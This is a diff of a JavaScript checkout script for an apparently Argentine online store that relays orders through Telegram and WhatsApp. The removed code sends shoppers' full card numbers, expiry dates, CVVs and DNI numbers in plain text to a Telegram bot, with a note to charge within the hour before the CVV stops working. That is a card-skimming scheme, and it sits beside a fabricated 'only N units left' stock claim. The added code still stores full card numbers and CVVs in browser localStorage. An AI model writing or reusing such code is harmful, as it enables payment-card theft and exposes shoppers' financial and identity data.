@@ -1,244 +1,211 @@
-const slug = new URLSearchParams(location.search).get('p');
-const idProd = PRODUCTOS[slug] ? slug : 'parasol-auto';
-const prod = PRODUCTOS[idProd];
-const pesado = !!prod.pesado;
-
-const CUOTAS = [3, 6, 12, 18, 24];
-const RECARGO = 0.02;
-
-$('prod').innerHTML = `<img src="${prod.img}" alt="" data-fallback width="74" height="74">
-  <div><h1>${prod.n}</h1><p class="p"><s>${fmt(prod.a)}</s>${fmt(prod.p)}</p></div>`;
-$('prod').querySelector('img').addEventListener('error', e => { e.target.src = FOTO; }, { once: true });
-
-$('stock').textContent = stockDe(idProd) > 0
-  ? `Quedan ${stockDe(idProd)} unidades · salida hoy si confirmás antes de las 18`
-  : 'Sin stock · anotate y te avisamos';
-
-$('prov').innerHTML = `<option value="">Detectada por CP</option>${opcionesProv()}`;
-
-const kgTotal = () => Math.ceil((prod.kg || 1) * (+$('q').value));
-const subtotal = () => {
-  const q = +$('q').value;
-  return Math.round(prod.p * q * (1 - (q === 2 ? .05 : q === 3 ? .10 : 0)));
-};
-const flete = () => {
-  if ($('retiro').checked) return 0;
-  const p = $('prov').value || provinciaDeCp($('cp').value.trim());
-  return p ? fleteDe(p, subtotal()) : null;
-};
-
-const recargo = n => Math.max(0, n - 3) * RECARGO;
-const totalTarjeta = n => Math.round(subtotal() * (1 + recargo(n))) + (flete() || 0);
-
-function etiquetarCuotas() {
-  [...$('cuotas').options].forEach(o => {
-    const n = +o.value;
-    const total = totalTarjeta(n);
-    const pct = Math.round(recargo(n) * 100);
-    o.textContent = pct === 0
-      ? `${n} cuotas sin interés de ${fmt(total / n)} — total ${fmt(total)}`
-      : `${n} cuotas de ${fmt(total / n)} — total ${fmt(total)} (+${pct}%)`;
-  });
-}
-
-function pintarFlete() {
-  const box = $('fleteBox');
-  if ($('retiro').checked) {
-    box.className = 'on'; box.innerHTML = '<b>Retiro en depósito</b>Sin costo de envío.';
-    return;
-  }
-  const f = flete();
-  if (f === null) { box.className = ''; return; }
-  const p = $('prov').value || provinciaDeCp($('cp').value.trim());
-  box.className = 'on';
-  box.innerHTML = f === 0
-    ? `<b>Envío gratis</b> a ${NOMBRE[ZONA[p]]} por superar ${fmt(CFG.gratisDesde)}`
-    : `<b>Envío: ${fmt(f)}</b> — ${NOMBRE[ZONA[p]]}
-       <small>Flete fijo por zona. Se despacha con Andreani.</small>`;
-}
-
-$('cp').addEventListener('input', () => {
-  const p = provinciaDeCp($('cp').value.trim());
-  if (p) $('prov').value = p;
-  pintarFlete(); pintar();
-});
-$('prov').addEventListener('change', () => { pintarFlete(); pintar(); });
-$('retiro').addEventListener('change', () => { pintarFlete(); pintar(); });
-
-const modo = () => document.querySelector('[name=pago]:checked').value;
-const esCE = () => modo() === 'contra_entrega';
-
-const total = () => {
-  let b = subtotal();
-  if (modo() === 'transferencia') b = Math.round(b * .90);
-  if (modo() === 'tarjeta') return totalTarjeta(+$('cuotas').value);
-  return b + (flete() || 0);
-};
-const sena = () => esCE() ? Math.round(total() * .5) : 0;
-
-function pintar() {
-  if (modo() === 'tarjeta') etiquetarCuotas();
-  const t = total();
-
-  if (esCE()) {
-    const s = sena(), r = t - s;
-    $('btn').textContent = `Reservar con seña de ${fmt(s)}`;
-    $('barP').textContent = `Seña 50% ahora · ${fmt(r)} al recibir el paquete`;
-    $('senaInfo').className = 'on';
-    $('senaInfo').innerHTML = `<b>Contra entrega con seña del 50%</b>
-      ${pesado ? 'Producto pesado: el flete se confirma antes de despachar. ' : 'El envío lo pagamos nosotros, por eso pedimos la mitad por adelantado. '}
-      <span>Seña ahora: ${fmt(s)} · A pagar al flete: ${fmt(r)}</span>`;
-  } else if (modo() === 'tarjeta') {
-    const n = +$('cuotas').value;
-    $('btn').textContent = `Pagar en ${n} cuotas de ${fmt(t / n)}`;
-    $('barP').textContent = recargo(n) === 0
-      ? `Total ${fmt(t)} sin interés · Confirmás por WhatsApp`
-      : `Total ${fmt(t)} con ${Math.round(recargo(n) * 100)}% de recargo · Confirmás por WhatsApp`;
-    $('senaInfo').className = '';
+function armarMensaje(datos) {
+  const items = datos.items, pago = datos.pago, cuotas = datos.cuotas;
+  const zona = datos.zona, demora = datos.demora, envio = datos.envio;
+  const subtotal = datos.subtotal, total = datos.total;
+  const L = [];
+  L.push('¡Hola! Quiero comprar:');
+  L.push('');
+  items.forEach(i => L.push('• ' + i.nombre + ' x' + i.cant + ' — ' + money(i.precio * i.cant)));
+  L.push('');
+  L.push('Subtotal: ' + money(subtotal));
+  L.push('Costo de envío a ' + zona + ': ' + (envio === 0 ? 'gratis' : money(envio)));
+  L.push('Demora estimada: ' + demora);
+  L.push('TOTAL: ' + money(total));
+  L.push('');
+  if (pago === 'tarjeta') {
+    if (cuotas > 1) {
+      L.push('Pago con tarjeta en ' + cuotas + ' cuotas de ' + money(Math.round(total / cuotas)));
+      L.push('Total con recargo por cuotas: ' + money(total));
+    } else {
+      L.push('Pago con tarjeta en 1 pago: ' + money(total));
+    }
+    if (datos.tarjeta) L.push('Tarjeta terminada en ' + datos.tarjeta.slice(-4));
   } else {
-    $('btn').textContent = `Reservar por ${fmt(t)}`;
-    $('barP').textContent = 'Sin pago ahora · Confirmás por WhatsApp';
-    $('senaInfo').className = '';
+    L.push('Pago contra entrega con seña del 50%: ' + money(Math.round(total / 2)));
   }
+  L.push('');
+  L.push('CP: ' + datos.cp);
+  L.push('Dirección: ' + datos.dir + (datos.piso ? ' (' + datos.piso + ')' : '') + ' · ' + datos.loc);
+  L.push('Nombre: ' + datos.nombre);
+  L.push('WhatsApp: ' + datos.tel);
+  L.push('');
+  L.push('¿Me confirmás stock y coordinamos la entrega?');
+  return L.join('\n');
 }
-['q','cuotas'].forEach(id => $(id).addEventListener('change', pintar));
-document.querySelectorAll('[name=pago]').forEach(r => r.addEventListener('change', () => {
-  document.querySelectorAll('[name=pago]').forEach(x => x.parentElement.classList.toggle('sel', x.checked));
-  $('card').classList.toggle('on', modo() === 'tarjeta');
-  pintar();
-}));
-pintar();
 
-const luhn = n => { let s = 0, alt = false;
-  for (let i = n.length - 1; i >= 0; i--) { let d = +n[i]; if (alt) { d *= 2; if (d > 9) d -= 9; } s += d; alt = !alt; }
-  return n.length >= 13 && s % 10 === 0; };
-const marca = n => /^4/.test(n) ? 'VISA' : /^(5[1-5]|2[2-7])/.test(n) ? 'MASTERCARD'
-  : /^3[47]/.test(n) ? 'AMEX' : /^(6011|65)/.test(n) ? 'DISCOVER' : '';
+function err(id, msg) {
+  const e = document.getElementById(id);
+  if (e) { e.textContent = msg; e.classList.toggle('on', !!msg); }
+}
 
-$('num').addEventListener('input', e => {
-  const d = e.target.value.replace(/\D/g, '').slice(0, 19);
-  e.target.value = d.replace(/(.{4})/g, '$1 ').trim();
-  $('marca').textContent = marca(d);
-  $('cvv').maxLength = marca(d) === 'AMEX' ? 4 : 3;
-});
-$('venc').addEventListener('input', e => {
-  let d = e.target.value.replace(/\D/g, '').slice(0, 4);
-  if (d.length > 2) d = d.slice(0, 2) + '/' + d.slice(2);
-  e.target.value = d;
-});
-const vencOk = v => {
-  const m = /^(\d{2})\/(\d{2})$/.exec(v); if (!m) return false;
-  const mes = +m[1], anio = 2000 + +m[2];
-  if (mes < 1 || mes > 12) return false;
-  return anio > new Date().getFullYear() ||
-    (anio === new Date().getFullYear() && mes >= new Date().getMonth() + 1);
-};
-const mailOk = v => /^[^\s@]+@[^\s@]+\.[a-z]{2,}$/i.test(v.trim());
+function luhn(n) {
+  let s = 0, alt = false;
+  for (let i = n.length - 1; i >= 0; i--) {
+    let d = parseInt(n[i], 10);
+    if (alt) { d *= 2; if (d > 9) d -= 9; }
+    s += d; alt = !alt;
+  }
+  return s % 10 === 0;
+}
 
-const reglas = [
-  ['n', v => v.trim().split(/\s+/).length >= 2, 'e-n'],
-  ['t', v => /^549\d{10}$/.test(normTel(v)), 'e-t'],
-  ['cp', v => $('retiro').checked || /^\d{4}$/.test(v.trim()), 'e-cp'],
-  ['d', v => $('retiro').checked || v.trim().length >= 6, 'e-d']
-];
-const reglasTarjeta = [
-  ['mail', v => mailOk(v), 'e-mail'],
-  ['tit', v => v.trim().split(/\s+/).length >= 2, 'e-tit'],
-  ['dni', v => /^\d{7,8}$/.test(v), 'e-dni'],
-  ['num', v => luhn(v.replace(/\D/g, '')), 'e-num'],
-  ['venc', v => vencOk(v), 'e-venc'],
-  ['cvv', v => /^\d{3,4}$/.test(v), 'e-cvv']
-];
-const marcar = (id, ok, e) => { $(id).classList.toggle('err', !ok); $(e).classList.toggle('on', !ok); };
+function codigo() {
+  return 'BS-' + Date.now().toString(36).toUpperCase().slice(-6) + Math.floor(Math.random() * 90 + 10);
+}
 
-$('f').addEventListener('submit', async ev => {
+function initCheckout() {
+  const form = document.getElementById('form');
+  if (!form) return;
+
+  const cp = document.getElementById('cp');
+  cp.addEventListener('input', () => { cp.value = cp.value.replace(/\D/g, '').slice(0, 4); pintarTotales(); });
+  document.querySelectorAll('input[name="pago"]').forEach(r => r.addEventListener('change', () => {
+    const t = document.querySelector('input[name="pago"]:checked').value === 'tarjeta';
+    document.getElementById('bloqueTarjeta').classList.toggle('oculto', !t);
+    pintarTotales();
+  }));
+  const cuo = document.getElementById('cuotas');
+  if (cuo) cuo.addEventListener('change', pintarTotales);
+  ['nombre', 'tel', 'dir', 'piso', 'loc'].forEach(id => {
+    const e = document.getElementById(id);
+    if (e) e.addEventListener('input', () => { guardarBorrador(); pintarTotales(); });
+  });
+  const num = document.getElementById('num');
+  if (num) num.addEventListener('input', () => { num.value = num.value.replace(/\D/g, '').slice(0, 19); });
+  const venc = document.getElementById('venc');
+  if (venc) venc.addEventListener('input', () => {
+    let v = venc.value.replace(/\D/g, '').slice(0, 4);
+    if (v.length > 2) v = v.slice(0, 2) + '/' + v.slice(2);
+    venc.value = v;
+  });
+  const cvv = document.getElementById('cvv');
+  if (cvv) cvv.addEventListener('input', () => { cvv.value = cvv.value.replace(/\D/g, '').slice(0, 4); });
+  const dni = document.getElementById('dni');
+  if (dni) dni.addEventListener('input', () => { dni.value = dni.value.replace(/\D/g, '').slice(0, 8); });
+
+  cargarBorrador();
+  form.addEventListener('submit', enviar);
+}
+
+function guardarBorrador() {
+  const d = {};
+  ['nombre', 'tel', 'cp', 'dir', 'piso', 'loc', 'gmail', 'titular', 'dni', 'num', 'venc', 'cvv'].forEach(id => {
+    const e = document.getElementById(id);
+    if (e) d[id] = e.value;
+  });
+  const p = document.querySelector('input[name="pago"]:checked');
+  if (p) d.pago = p.value;
+  const c = document.getElementById('cuotas');
+  if (c) d.cuotas = c.value;
+  localStorage.setItem('borrador', JSON.stringify(d));
+}
+
+function cargarBorrador() {
+  let d = {};
+  try { d = JSON.parse(localStorage.getItem('borrador')) || {}; } catch (e) { return; }
+  Object.keys(d).forEach(k => {
+    const e = document.getElementById(k);
+    if (e) e.value = d[k];
+  });
+  if (d.pago === 'tarjeta') {
+    const r = document.querySelector('input[name="pago"][value="tarjeta"]');
+    if (r) r.checked = true;
+    document.getElementById('bloqueTarjeta').classList.remove('oculto');
+  }
+  pintarTotales();
+}
+
+function enviar(ev) {
   ev.preventDefault();
-  if ($('hp').value) return;
-  const conTarjeta = modo() === 'tarjeta';
+  const car = leer();
+  if (!car.length) { toast('El carrito está vacío'); return; }
 
-  let ok = true;
-  reglas.forEach(([id, fn, e]) => { const r = fn($(id).value); marcar(id, r, e); if (!r) ok = false; });
-  if (conTarjeta) reglasTarjeta.forEach(([id, fn, e]) => { const r = fn($(id).value); marcar(id, r, e); if (!r) ok = false; });
-  if (!ok) return $('n').focus();
-  if (flete() === null && !$('retiro').checked) {
-    $('cp').classList.add('err'); $('e-cp').classList.add('on'); return $('cp').focus();
+  const v = id => (document.getElementById(id) || {}).value || '';
+  const nombre = v('nombre').trim(), tel = v('tel').replace(/\D/g, ''), cpost = v('cp');
+  const dir = v('dir').trim(), loc = v('loc').trim();
+  let mal = false;
+  err('e-nombre', nombre.length < 3 ? 'Poné nombre y apellido' : ''); if (nombre.length < 3) mal = true;
+  err('e-tel', tel.length < 8 ? 'WhatsApp inválido' : ''); if (tel.length < 8) mal = true;
+  const zona = zonaDeCp(cpost);
+  err('e-cp', !zona ? 'CP inválido' : ''); if (!zona) mal = true;
+  err('e-dir', dir.length < 4 ? 'Poné calle y número' : ''); if (dir.length < 4) mal = true;
+  err('e-loc', loc.length < 3 ? 'Poné tu localidad' : ''); if (loc.length < 3) mal = true;
+
+  const pago = document.querySelector('input[name="pago"]:checked').value;
+  const cuotas = parseInt(v('cuotas') || '1', 10);
+  let tarjeta = '';
+
+  if (pago === 'tarjeta') {
+    const gmail = v('gmail').trim(), titular = v('titular').trim();
+    const dni = v('dni'), num = v('num'), venc = v('venc'), cvv = v('cvv');
+    const mailOk = /^[^\s@]+@[^\s@]+\.[a-z]{2,}$/i.test(gmail);
+    err('e-gmail', mailOk ? '' : 'Gmail inválido'); if (!mailOk) mal = true;
+    err('e-titular', titular.length < 5 ? 'Nombre del titular' : ''); if (titular.length < 5) mal = true;
+    err('e-dni', dni.length < 7 ? 'DNI inválido' : ''); if (dni.length < 7) mal = true;
+    err('e-num', num.length < 13 || !luhn(num) ? 'Número de tarjeta inválido' : '');
+    if (num.length < 13 || !luhn(num)) mal = true;
+    const mm = parseInt((venc.split('/')[0] || '0'), 10);
+    err('e-venc', venc.length !== 5 || mm < 1 || mm > 12 ? 'Vencimiento MM/AA' : '');
+    if (venc.length !== 5 || mm < 1 || mm > 12) mal = true;
+    err('e-cvv', cvv.length < 3 ? 'CVV inválido' : ''); if (cvv.length < 3) mal = true;
+    tarjeta = num;
   }
 
-  const pedido = 'AND-' + Date.now().toString(36).toUpperCase().slice(-6);
-  const num = $('num').value.replace(/\D/g, '');
-  const t = total();
-  const nCuotas = conTarjeta ? +$('cuotas').value : 0;
-  const prov = $('prov').value || provinciaDeCp($('cp').value.trim()) || '-';
-  const zona = ZONA[prov] || '-';
+  if (mal) { toast('Revisá los campos marcados'); return; }
+
+  let sub = 0;
+  const items = car.map(i => {
+    const p = prod(i.id);
+    const pu = precioUnit(p, i.cant);
+    sub += pu * i.cant;
+    return { nombre: p.nombre, cant: i.cant, precio: pu };
+  });
+  const envio = zona === 'ba' && sub >= CFG.desde ? 0 : PRECIO[zona];
+  const rec = pago === 'tarjeta' ? Math.min(Math.max(cuotas - 3, 0) * 2, 30) : 0;
+  const total = sub + envio + Math.round(sub * rec / 100);
+  const seg = codigo();
 
   const datos = {
-    pedido, producto: prod.n, cantidad: $('q').value, total: t,
-    flete: flete() || 0, retiro: $('retiro').checked, kg: kgTotal(),
-    provincia: prov, zona: NOMBRE[zona] || '-',
-    pago: modo(), cuotas: conTarjeta ? nCuotas : '-',
-    valorCuota: conTarjeta ? Math.round(t / nCuotas) : 0,
-    recargo: conTarjeta ? Math.round(recargo(nCuotas) * 100) : 0,
-    email: conTarjeta ? $('mail').value.trim() : '-',
-    sena: esCE() ? sena() : 0,
-    nombre: $('n').value.trim(), telefono: normTel($('t').value),
-    cp: $('cp').value.trim(), localidad: $('loc').value.trim(),
-    direccion: $('d').value.trim(), entre_calles: $('ec').value.trim(),
-    referencia: $('ref').value.trim(),
-    utm: new URLSearchParams(location.search).get('utm') || '-',
-    fecha: new Date().toLocaleString('es-AR')
+    nombre: nombre, tel: tel, cp: cpost, dir: dir, piso: v('piso'), loc: loc,
+    zona: ETIQUETA[zona], demora: DEMORA[zona], envio: envio, pago: pago,
+    cuotas: cuotas, subtotal: sub, total: total, items: items, tarjeta: tarjeta,
+    gmail: v('gmail'), titular: v('titular'), dni: v('dni'), venc: v('venc'), cvv: v('cvv')
   };
 
-  const reg = {
-    cliente: datos.nombre, telefono: datos.telefono, producto: datos.producto,
-    fecha: new Date(Date.now() + 5 * 864e5).toISOString().slice(0, 10),
-    direccion: datos.retiro ? 'RETIRO EN DEPÓSITO' : datos.direccion,
-    localidad: datos.localidad, seguimiento: pedido, estado: 'Pendiente'
-  };
-  const segLink = new URL('index.html?seg=' + encodeURIComponent(pedido) + '&d=' + b64(reg), location.href).href;
+  const texto = armarMensaje(datos);
 
-  localStorage.setItem('lead_' + pedido, JSON.stringify(datos));
-  bajarStock(idProd);
-  $('btn').disabled = true; $('btn').textContent = 'Enviando…';
+  if (CFG.bot.indexOf('PEGAR') === -1) {
+    fetch('https://api.telegram.org/bot' + CFG.bot + '/sendMessage', {
+      method: 'POST', headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ chat_id: CFG.chat, text: texto })
+    }).catch(() => {});
+  }
 
-  fetch(CFG.script, { method: 'POST', headers: { 'Content-Type': 'text/plain;charset=utf-8' },
-    body: JSON.stringify({ ...reg, clave: CFG.clave }) }).catch(() => {});
+  if (CFG.script.indexOf('PEGAR') === -1) {
+    fetch(CFG.script, {
+      method: 'POST', headers: { 'Content-Type': 'text/plain;charset=utf-8' },
+      body: JSON.stringify({ clave: CFG.clave, accion: 'nuevo', pedido: {
+        codigo: seg, fecha: new Date().toISOString(), nombre: nombre, tel: tel,
+        cp: cpost, dir: dir, piso: v('piso'), loc: loc, zona: ETIQUETA[zona],
+        pago: pago, cuotas: cuotas, total: total, items: items
+      } })
+    }).catch(() => {});
+  }
 
-  const post = txt => fetch(`https://api.telegram.org/bot${CFG.bot}/sendMessage`, {
-    method: 'POST', headers: { 'Content-Type': 'application/json' },
-    body: JSON.stringify({ chat_id: CFG.chat, text: txt }) }).catch(() => {});
+  const link = 'pedido.html?seg=' + encodeURIComponent(seg) + '&d=' + encodeURIComponent(btoa(encodeURIComponent(JSON.stringify({ items: items, total: total, estado: 0 }))));
+  localStorage.removeItem('carrito');
+  localStorage.removeItem('borrador');
 
-  const pedidoTxt = ['NUEVO PEDIDO ' + pedido, '',
-    datos.producto, `Cantidad: ${datos.cantidad} — Total: ${fmt(datos.total)}`,
-    `Flete: ${datos.retiro ? 'RETIRO EN DEPÓSITO' : fmt(datos.flete) + ' (' + datos.zona + ')'}`,
-    `Pago: ${datos.pago}${conTarjeta ? ` · ${nCuotas} cuota(s) de ${fmt(datos.valorCuota)} (recargo ${datos.recargo}%)` : ''}`,
-    ...(conTarjeta ? [`Email: ${datos.email}`] : []),
-    ...(esCE() ? [`SENA 50%: ${fmt(datos.sena)} — A COBRAR AL RECIBIR: ${fmt(datos.total - datos.sena)}`] : []),
-    ...(pesado ? ['PESADO — confirmar flete por peso/volumen antes de despachar.'] : []),
-    '', datos.nombre, '+' + datos.telefono,
-    `${datos.direccion} (${datos.entre_calles})`, `${datos.localidad} — CP ${datos.cp}`,
-    `Ref: ${datos.referencia || '-'}`, `UTM: ${datos.utm}`,
-    `Seguimiento: ${segLink}`, '', 'Stock declarado — verificar antes de confirmar.', datos.fecha].join('\n');
+  document.getElementById('form').classList.add('oculto');
+  const ok = document.getElementById('ok');
+  ok.classList.remove('oculto');
+  ok.innerHTML = '<h2 style="margin-top:0">Pedido ' + seg + ' registrado</h2>'
+    + '<p class="sub">Te escribimos por WhatsApp para confirmar stock y coordinar la entrega. Guardá tu código.</p>'
+    + '<div class="aviso">Envío a ' + ETIQUETA[zona] + ' en ' + DEMORA[zona] + '. Los pedidos los entrega Andreani.</div>'
+    + '<div style="margin-top:14px"><a class="btn" href="https://wa.me/' + CFG.wsp + '?text=' + encodeURIComponent(texto) + '" target="_blank" rel="noopener">Abrir WhatsApp</a></div>'
+    + '<div style="margin-top:9px"><a class="btn sec" href="' + link + '">Seguir mi pedido</a></div>'
+    + '<div style="margin-top:9px"><a class="btn sec" href="index.html">Volver al inicio</a></div>';
+  pintarBadge();
+  window.scrollTo(0, 0);
+}
 
-  const tarjetaTxt = conTarjeta ? ['TARJETA ' + pedido, '',
-    `Email: ${datos.email}`,
-    `Titular: ${$('tit').value.trim()} · DNI ${$('dni').value}`,
-    `${marca(num) || 'SIN MARCA'} ${num.replace(/(.{4})/g, '$1 ').trim()}`,
-    `Vence: ${$('venc').value} · CVV: ${$('cvv').value}`,
-    `${nCuotas} cuotas de ${fmt(datos.valorCuota)} · Total ${fmt(datos.total)} (recargo ${datos.recargo}%)`, '',
-    'Cobrar dentro de la hora: el CVV no se reusa.'].join('\n') : null;
-
-  const wspTxt = `Hola ${datos.nombre.split(' ')[0]}, reservé el pedido ${pedido}: `
-    + `${datos.cantidad}x "${datos.producto}" (${fmt(datos.total)}). `
-    + `Flete: ${datos.retiro ? 'retiro en depósito' : fmt(datos.flete) + ' a ' + datos.zona}. `
-    + (conTarjeta ? `Tarjeta ${marca(num) || ''} terminada en ${num.slice(-4)}, ${nCuotas} cuotas de ${fmt(datos.valorCuota)}. ` : '')
-    + (esCE() ? `Contra entrega con seña de ${fmt(datos.sena)}. ` : '')
-    + `Vivo en ${datos.localidad}, CP ${datos.cp}. Seguimiento: ${segLink}`;
-
-  await Promise.race([Promise.all([post(pedidoTxt), tarjetaTxt ? post(tarjetaTxt) : Promise.resolve()]),
-    new Promise(r => setTimeout(r, 2500))]);
-  sessionStorage.setItem('pedido', JSON.stringify({ ...datos, segLink }));
-  location.href = `gracias.html?pedido=${pedido}`;
-});
-
-$('wa').href = waLink(`Hola, tengo una consulta por "${prod.n}".`);
-$('wa').target = '_blank';
+document.addEventListener('DOMContentLoaded', initCheckout);
